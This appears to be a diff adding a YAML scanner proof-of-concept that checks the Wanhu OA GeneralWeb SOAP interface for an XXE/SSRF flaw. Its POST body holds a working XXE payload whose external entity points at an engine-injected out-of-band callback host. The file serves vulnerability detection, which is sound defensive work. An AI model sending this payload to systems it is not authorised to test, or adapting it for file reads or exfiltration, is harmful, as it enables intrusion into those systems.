@@ -1,0 +1,86 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1708
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /defaultroot/xfservices/./GeneralWeb
+    Headers: |-
+      Content-Type: text/xml;charset=UTF-8
+      SOAPAction:
+    PostData: |-
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:gen="http://com.whir.service/GeneralWeb">
+      <soapenv:Body>
+      <gen:OAManager>
+      <gen:input>
+      <?xml version="1.0" encoding="UTF-8"?>
+      <!DOCTYPE root [
+      <!ENTITY x SYSTEM "http://$oobDomain">]>
+      <root>&x;</root>
+      </gen:input>
+      </gen:OAManager>
+      </soapenv:Body>
+      </soapenv:Envelope>
+    AdditionalParams: ""
+    Remark: 探测请求：SSRF 参数指向反连地址（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-918
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - wanhu
+Tags:
+  - ssrf
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 万户OA系统接口GeneralWeb存在XXE漏洞
+    Description: |-
+      SSRF 参数指向反连地址（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: 万户OA系统接口GeneralWeb存在XXE漏洞
+  en:
+    Name: Wanhu SSRF (OOB)
+    Description: |-
+      The SSRF parameter points at the OOB address ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Wanhu
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
